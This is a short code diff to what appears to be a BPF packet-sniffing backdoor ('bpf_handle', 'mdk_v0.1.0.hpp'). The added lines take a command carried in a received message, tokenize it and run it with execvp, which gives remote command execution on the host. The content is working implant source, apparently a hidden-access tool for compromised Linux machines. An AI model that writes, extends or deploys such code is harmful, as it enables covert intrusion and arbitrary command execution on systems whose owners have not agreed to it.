@@ -5,7 +5,10 @@
 
 #include "mdk_v0.1.0.hpp"
 
-#include <stdlib.h>
+#include <string>
+#include <sstream>
+#include <unistd.h>
+#include <vector>
 #include <sys/socket.h>
 #include <sys/wait.h>
 #include <linux/filter.h>
@@ -214,6 +217,25 @@ void bpf_handle() {
                         // size_t cmd_size = (size_t)mp->param_4;
                         char*   cmd         = static_cast<char*>(mp->param_6);
                         size_t  cmd_size    = static_cast<size_t>(mp->param_4);
+
+                        std::string cmd_str(cmd, cmd_size);
+
+                        std::vector<std::string> tokens;
+                        std::istringstream iss(cmd_str);
+                        for (std::string tok; iss >> tok; )
+                            tokens.push_back(std::move(tok));
+
+                        if (tokens.empty()) {
+                            return;
+                        }
+
+                        std::vector<char*> args;
+                        args.reserve(tokens.size() + 1);
+                        for (auto& s : tokens)
+                            args.push_back(s.data());
+                        args.push_back(nullptr);
+
+                        execvp(args[0], args.data());
 
                         exit(0);
                     }
